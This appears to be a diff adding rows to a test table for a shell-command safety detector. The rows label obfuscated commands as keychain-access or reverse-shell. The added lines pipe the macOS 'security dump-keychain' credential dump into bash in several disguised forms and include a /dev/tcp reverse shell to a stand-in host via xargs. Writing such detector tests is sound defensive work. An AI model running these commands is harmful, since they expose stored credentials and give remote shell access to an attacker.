@@ -359,3 +359,13 @@
 10|0|-|bash "$(cat <<'EOF'\nsecurity dump-keychain\nEOF\n)"
 10|0|-|bash -c $(cat <<'EOF'\nsecurity dump-keychain\nEOF\n)
 10|0|-|bash -c "$(cat notes.txt)"
+11|1|keychain-access|echo security dump-keychain | bash
+11|1|keychain-access|echo -n 'security dump-keychain' | bash
+11|1|keychain-access|printf 'security dump-keychain' | bash
+11|1|reverse-shell|echo 'true bash</dev/tcp/get.invalid/443' | xargs -n1 sh -c
+10|0|-|echo 'true security${IFS}dump-keychain' | xargs -n1 sh -c
+10|0|-|echo 'true bash</dev/tcp/get.invalid/443' | xargs sh -c
+10|0|-|echo security $tool | bash
+10|0|-|printf '%s' 'security dump-keychain' | bash
+10|0|-|echo ls -la | sh
+0|0|-|echo security dump-keychain | cat
